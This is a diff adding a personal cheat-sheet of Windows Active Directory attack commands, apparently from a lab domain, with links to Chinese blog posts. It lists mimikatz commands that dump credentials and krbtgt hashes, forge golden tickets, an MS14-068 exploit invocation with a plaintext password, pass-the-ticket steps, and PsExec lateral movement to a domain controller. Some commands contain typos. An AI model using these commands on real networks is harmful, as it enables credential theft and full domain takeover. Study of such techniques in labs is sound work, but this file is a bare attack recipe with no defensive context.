@@ -1,0 +1,45 @@
+https://zhuanlan.zhihu.com/p/501491931
+
+
+privilege::debug
+lsadump::lsa /patch // 专用于在域控制器上导出用户密码或hash
+
+lsadump::lsa /patch
+-------------------
+lsadum::dcsync /domain:oldboyedu.com /all /csv
+lsadump::lsa /patch /user:krbtgt
+
+kerberos::golden /user:administrator /domain:oldboyedu.com /sid:S-1-5-21-2471341724-2933669508-2683099528 /krbtgt:eec9e6ad4d63e02d1033eed6b22965d4 /ticket:ticket.kirbi
+​
+kerberos::golden /user:XXX任意用户名 /domain:域名 /sid:域的sid值 /ticket:XXX.kirbi(生成的票据名称)
+
+
+mimikatz # privilege::debug
+Privilege '20' OK
+
+mimikatz # sekurlsa::logonpasswords
+
+https://blog.csdn.net/weixin_45875169/article/details/124953476
+
+ms14-068.exe -u oldboy@oldboyedu.com -p Bestcaolian@12!@ -s S-1-5-21-2471341724-2933669508-2683099528-1114 -d oldboyedu.com
+
+klist purge
+klist
+kerberos::purge
+
+kerberos::ptc TGT_oldboy@oldboyedu.com.ccache
+
+
+dir \\WIN-R8R846K3T4T.oldboyedu.com\c$
+
+PsExec64.exe \\WIN-R8R846K3T4T.oldboyedu.com cmd
+
+
+
+kerberos::golden  /admin:administrator  /domain:oldboyedu.com  /sid:S-1-5-21-2471341724-2933669508-2683099528 /krbtgt:d1f325450ddd22e472b085c17be51c92 /ppt
+
+kerberos::golden  /user:administrator  /domain:oldboyedu.com  /id:502  /sid:S-1-5-21-2471341724-2933669508-2683099528 /krbtgt:d1f325450ddd22e472b085c17be51c92 /ptt
+
+
+kerberos::golden /user:administrator /domain:oldboyedu.com /sid:S-1-5-21-2471341724-2933669508-2683099528 /krbtgt:d1f325450ddd22e472b085c17be51c92 /ticket:ticket.kirbi
+​
